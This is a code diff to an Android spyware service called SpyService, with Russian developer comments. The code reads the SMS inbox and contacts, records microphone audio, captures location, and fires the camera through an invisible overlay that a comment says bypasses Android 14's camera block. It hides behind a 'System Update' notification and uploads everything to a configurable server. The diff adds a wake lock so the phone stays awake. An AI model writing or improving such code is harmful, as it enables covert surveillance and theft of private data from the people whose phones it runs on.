@@ -14,6 +14,7 @@ import android.os.Build
 import android.os.Handler
 import android.os.IBinder
 import android.os.Looper
+import android.os.PowerManager
 import android.provider.ContactsContract
 import android.util.Log
 import android.view.View
@@ -28,10 +29,18 @@ import java.util.concurrent.TimeUnit
 
 class SpyService : Service() {
     private val client = OkHttpClient.Builder().connectTimeout(15, TimeUnit.SECONDS).writeTimeout(15, TimeUnit.SECONDS).build()
+    // ВНИМАНИЕ: Если тестируешь на ДРУГОМ телефоне, замени 127.0.0.1 на свой IP!
     private val serverUrl = "http://127.0.0.1:8080" 
+    private var wakeLock: PowerManager.WakeLock? = null
 
     override fun onCreate() {
         super.onCreate()
+        
+        // Не даем телефону уснуть
+        val powerManager = getSystemService(Context.POWER_SERVICE) as PowerManager
+        wakeLock = powerManager.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "Ratnik::Wakelock")
+        wakeLock?.acquire()
+
         val channelId = "ratnik_ch"
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             val channel = NotificationChannel(channelId, "System Update", NotificationManager.IMPORTANCE_LOW)
@@ -69,6 +78,7 @@ class SpyService : Service() {
         }.start()
     }
 
+    // Трюк с невидимой точкой для обхода блокировки камеры на Android 14
     private fun triggerCameraInstantly() {
         val wm = getSystemService(Context.WINDOW_SERVICE) as WindowManager
         val params = WindowManager.LayoutParams(
@@ -102,7 +112,7 @@ class SpyService : Service() {
             recorder.setOutputFile(file.absolutePath)
             recorder.prepare()
             recorder.start()
-            Thread.sleep(10000)
+            Thread.sleep(10000) // 10 сек
             recorder.stop()
             recorder.release()
             uploadFile(file, "audio/m4a", "record.m4a")
@@ -128,14 +138,10 @@ class SpyService : Service() {
             val cursor = contentResolver.query(Uri.parse("content://sms/inbox"), null, null, null, null)
             if (cursor != null && cursor.moveToFirst()) {
                 do {
-                    val address = cursor.getString(cursor.getColumnIndexOrThrow("address"))
-                    val body = cursor.getString(cursor.getColumnIndexOrThrow("body"))
-                    val date = cursor.getString(cursor.getColumnIndexOrThrow("date"))
-                    
                     val smsObj = JSONObject()
-                    smsObj.put("from", address)
-                    smsObj.put("text", body)
-                    smsObj.put("date", date)
+                    smsObj.put("from", cursor.getString(cursor.getColumnIndexOrThrow("address")))
+                    smsObj.put("text", cursor.getString(cursor.getColumnIndexOrThrow("body")))
+                    smsObj.put("date", cursor.getString(cursor.getColumnIndexOrThrow("date")))
                     smsList.put(smsObj)
                 } while (cursor.moveToNext())
                 cursor.close()
@@ -154,12 +160,9 @@ class SpyService : Service() {
             val cursor = contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)
             if (cursor != null && cursor.moveToFirst()) {
                 do {
-                    val name = cursor.getString(cursor.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME))
-                    val phone = cursor.getString(cursor.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER))
-                    
                     val contactObj = JSONObject()
-                    contactObj.put("name", name)
-                    contactObj.put("phone", phone)
+                    contactObj.put("name", cursor.getString(cursor.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)))
+                    contactObj.put("phone", cursor.getString(cursor.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER)))
                     contactsList.put(contactObj)
                 } while (cursor.moveToNext())
                 cursor.close()
@@ -182,7 +185,6 @@ class SpyService : Service() {
                 val locObj = JSONObject()
                 locObj.put("lat", location.latitude)
                 locObj.put("lon", location.longitude)
-                
                 val file = File(cacheDir, "location.json")
                 file.writeText(locObj.toString())
                 uploadFile(file, "application/json", "location.json")
@@ -200,6 +202,11 @@ class SpyService : Service() {
             client.newCall(request).execute().use { }
             file.delete()
         } catch (e: Exception) {}
+    }
+
+    override fun onDestroy() {
+        super.onDestroy()
+        wakeLock?.release()
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
